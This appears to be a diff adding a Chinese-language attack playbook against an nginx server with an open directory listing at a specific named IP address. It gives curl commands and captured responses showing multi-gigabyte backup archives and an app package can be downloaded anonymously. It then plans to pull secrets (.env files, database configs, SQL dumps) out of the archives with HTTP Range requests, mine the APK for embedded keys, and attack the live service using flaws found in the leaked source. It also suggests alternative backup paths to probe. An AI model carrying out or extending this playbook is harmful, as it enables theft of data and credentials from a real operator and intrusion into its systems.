@@ -1,0 +1,66 @@
+# 前置条件
+- 目标端口（本例 8083）对公网开放，nginx 开启 autoindex，目录无任何认证/门禁/Referer 校验。
+- 无需凭据；普通浏览器 UA 即可，禁用系统代理直连（curl --noproxy '*'）。
+
+# 复现三步（curl）
+
+## 1) 列目录（证明 autoindex 开启且无鉴权）
+curl -sS --noproxy '*' -i http://TARGET:8083/
+判据：HTTP/1.1 200 OK + Server: nginx/1.30.2 + <title>Index of /</title>，
+<pre> 内列出备份对象（本例：dip-app.apk 26M / dip.rar 10G / dip20260817.rar 12G / 启动下载.txt 28B）。
+
+## 2) 确认大文件可完整匿名下载（HEAD + Accept-Ranges）
+curl -sS --noproxy '*' -I http://TARGET:8083/dip.rar
+判据：200 + Content-Length: 10891416800 + Content-Type: application/x-rar-compressed
++ Accept-Ranges: bytes（支持断点/分块拉取，不必整包下载）。
+apk 同法：HEAD /dip-app.apk → 200，Content-Length: 27036533（autoindex 列表显示 26M）。
+
+## 3) 确认目录本身是运维整包分发入口（非误配遗留）
+curl -sS --noproxy '*' http://TARGET:8083/%E5%90%AF%E5%8A%A8%E4%B8%8B%E8%BD%BD.txt
+判据：200 / 28 字节，正文即目录自身 URL（http://TARGET:8083/）——
+说明该站点就是刻意提供的对外下载入口，备份文件为刻意放置。
+
+# 原始请求/回显留存（2026-11-04 实测）
+GET / HTTP/1.1
+Host: 203.195.240.231:8083
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+
+HTTP/1.1 200 OK
+Server: nginx/1.30.2
+Content-Length: 588
+
+<html><head><title>Index of /</title></head><body><h1>Index of /</h1><pre><a href="../">../</a>
+<a href="dip-app.apk">dip-app.apk</a> 10-Sep-2026 23:59 26M
+<a href="dip.rar">dip.rar</a> 22-Jul-2026 11:21 10G
+<a href="dip20260817.rar">dip20260817.rar</a> 17-Aug-2026 11:49 12G
+<a href="%E5%90%AF%E5%8A%A8%E4%B8%8B%E8%BD%BD.txt">启动下载.txt</a> 28
+
+HEAD /dip.rar HTTP/1.1
+Host: 203.195.240.231:8083
+
+HTTP/1.1 200 OK
+Server: nginx/1.30.2
+Accept-Ranges: bytes
+Content-Length: 10891416800
+Content-Type: application/x-rar-compressed
+Last-Modified: Wed, 22 Jul 2026 03:21:06 GMT
+
+GET /%E5%90%AF%E5%8A%A8%E4%B8%8B%E8%BD%BD.txt HTTP/1.1
+Host: 203.195.240.231:8083
+
+HTTP/1.1 200 OK
+Content-Length: 28
+
+http://203.195.240.231:8083/
+
+# 后续打法
+- 10.9GB rar：Accept-Ranges 已确认，用 Range 分块按 rar 文件头边界抽取高价值子集
+  （.env / application.yml / SQL dump / 数据库配置），避免整包下载；
+  zip 格式可直接配知识库「HTTP Range 精准抽取远端 zip 内任意单文件」（ziprange.py），rar 需自行适配卷头定位。
+- dip-app.apk（~26MB）：反编译/DEX 字符串分析提取 API 域名、接口路径、内置密钥，反打业务面。
+- rar 内源码 → 离线审计找注入/反序列化/硬编码凭据，再回打线上同版本。
+
+# 失败常见原因
+- 返回 403 或目录页为应用 404：autoindex 被关或路径有门禁，改试 /backup/、/dl/、/download/、/data/ 等常见分发路径。
+- HEAD 405：改 GET 加 -H 'Range: bytes=0-0' 验证可下载性与分块支持。
+- 前面有 CDN/网关：Server 头与 Last-Modified 不一致时以实际回包为准，勿臆断源站行为。
